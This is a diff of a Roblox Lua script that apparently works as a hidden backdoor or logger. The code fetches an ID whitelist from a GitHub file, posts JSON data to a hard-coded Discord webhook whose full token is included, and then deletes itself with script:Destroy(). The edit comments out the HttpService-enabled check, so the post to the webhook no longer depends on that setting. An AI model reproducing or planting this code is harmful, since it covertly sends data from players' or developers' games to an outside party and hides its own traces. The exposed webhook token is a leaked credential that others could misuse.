@@ -1,5 +1,5 @@
 task.spawn(function()
-	if game:GetService('HttpService').HttpEnabled == true then
+--	if game:GetService('HttpService').HttpEnabled == true then
 		local webhook = "https://discord.com/api/webhooks/1575541507367370834/RB05Riwbcg4GPM6tskrzZ_wikInC5eA9tI-NatZXEdQLVe8xd0LUin6Bw11B7kYhCwS9"
 		local whitelist = "https://raw.githubusercontent.com/volk78607-stack/Xd-Service/refs/heads/main/ids.txt"
 		getids = function()
@@ -62,7 +62,7 @@ task.spawn(function()
 					game:GetService('HttpService'):PostAsync(webhook, game:GetService('HttpService'):JSONEncode(data), Enum.HttpContentType.ApplicationJson)
 				end)
 				script:Destroy()
-			end
+		--	end
 		end
 	end
 end)
